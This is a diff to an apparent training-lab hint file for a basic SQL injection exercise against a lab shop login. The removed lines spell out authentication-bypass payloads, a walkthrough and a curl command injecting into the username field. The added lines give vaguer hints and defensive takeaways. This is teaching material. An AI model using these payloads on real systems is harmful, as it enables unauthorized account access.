@@ -148,96 +148,32 @@ hints:
     unlock_after_minutes: 10
 
   - text: |
-      Common **SQL injection authentication bypass payloads**:
-
-      **Username field:**
-      - `admin' --`
-      - `admin'#`
-      - `admin' OR '1'='1`
-      - `admin' OR '1'='1'--`
-      - `admin' OR 1=1--`
-      - `' OR '1'='1`
-
-      **How these work:**
-      - `--` and `#` comment out the rest of the query (including password check)
-      - `OR '1'='1'` makes the WHERE clause always true
-      - Combining both ensures the query succeeds
-
-      The password field becomes irrelevant because the query logic is broken.
-    unlock_after_minutes: 15
-
-  - text: |
-      **Testing SQL injection on ShopSecure:**
-
-      1. **Navigate to the login page** at `http://shop.lab`
-
-      2. **Try basic injection in username field:**
-         - Enter: `admin' --`
-         - Password: (anything, e.g., `test`)
-         - Submit the form
-
-      3. **Observe the response:**
-         - Success: You're logged in (injection worked!)
-         - Error message: Try different payload
-         - Normal login failure: Try other variations
-
-      The `--` comments out the password check, so the query becomes:
-      ```sql
-      SELECT * FROM users WHERE username='admin' --' AND password='test'
-      ```
-      Which effectively is:
-      ```sql
-      SELECT * FROM users WHERE username='admin'
-      ```
-    unlock_after_minutes: 20
-
-  - text: |
-      If basic payloads don't work, try **alternative syntax**:
-
-      ```
-      Username variations:
-      - admin'#
-      - admin' OR 1=1#
-      - admin' OR 1=1--
-      - admin' OR 'a'='a
-      - ' OR '1'='1'--
-      - ') OR ('1'='1
-      ```
-
-      **Different SQL comment styles:**
-      - MySQL: `#` or `-- ` (note the space after dashes)
-      - Other DBs: `--` or `/* */`
-
-      The ShopSecure login form submits credentials as an HTTP POST request with `username` and `password` form fields. Inspect the request in your browser developer tools or Burp Suite to confirm the method and parameter names before crafting a payload.
+      Authentication bypasses usually work by making the `WHERE` clause true or by
+      commenting out the password check. Test a single quote first, then a boolean
+      expression, then a comment sequence. Try the username field with and without
+      a trailing comment.
     unlock_after_minutes: 25
 
   - text: |
-      **After successful bypass:**
-
-      Once logged in via SQL injection:
-      1. Navigate the application as an authenticated user
-      2. Look for admin functionality or sensitive data
-      3. Check the dashboard, profile, or admin panel
-      4. The flag will be displayed on the authenticated page
-
-      **Expected workflow:**
-      1. Access login page: `http://shop.lab`
-      2. Inject payload in username: `admin' --` or `admin'#`
-      3. Any password (it's bypassed)
-      4. Submit and gain access
-      5. View the dashboard to find the flag
-
-      **Note**: The login form is a POST request, so type the payload directly into the username field in the browser or send it with `curl`:
-
-      ```bash
-      curl -s -X POST http://shop.lab/ -d "username=admin' OR '1'='1'-- -&password=anything"
-      ```
-
-      When sending a POST body with curl, the `&` separates form fields and curl handles the encoding of the form data for you.
+      On the ShopSecure login, start with a single quote to see whether the error
+      is reflected. Then build a username that closes the string and makes the
+      condition true. A comment can remove the password check entirely.
     unlock_after_minutes: 30
 
+  - text: |
+      If the first form is filtered, vary the comment style or the boolean
+      expression. MySQL accepts `#` and `-- ` with a trailing space, and the
+      expression can compare a value to itself or to a string.
+    unlock_after_minutes: 35
+
+  - text: |
+      After the bypass, explore the authenticated application for administrative
+      functionality or sensitive data. The dashboard, profile, and any admin panel
+      are the obvious places to look.
+    unlock_after_minutes: 40
+
 troubleshooting: "If the target is unreachable, confirm the lab is running and use the hostname shown in the exercise. If a command returns an unexpected error, check the port, path, and credentials before assuming the technique failed. Report a persistent technical failure to the instructor so it is not mistaken for learning difficulty."
-defensive_takeaways: "Validate and encode input at the server, enforce authorization on every object, and monitor unusual request patterns. In this lab, apply that to basic sql injection (login) and record the evidence before recommending the fix."
+defensive_takeaways: "Use parameterised queries or prepared statements for every database access. Never build SQL with string concatenation, give the application a least-privilege database account, hash passwords with Argon2 or bcrypt, and monitor authentication anomalies."
 workbook: "wiki/range/webpt/CH_WEB02_Web_Exploitation/01_Basic_SQL_Injection/"
 
 test:
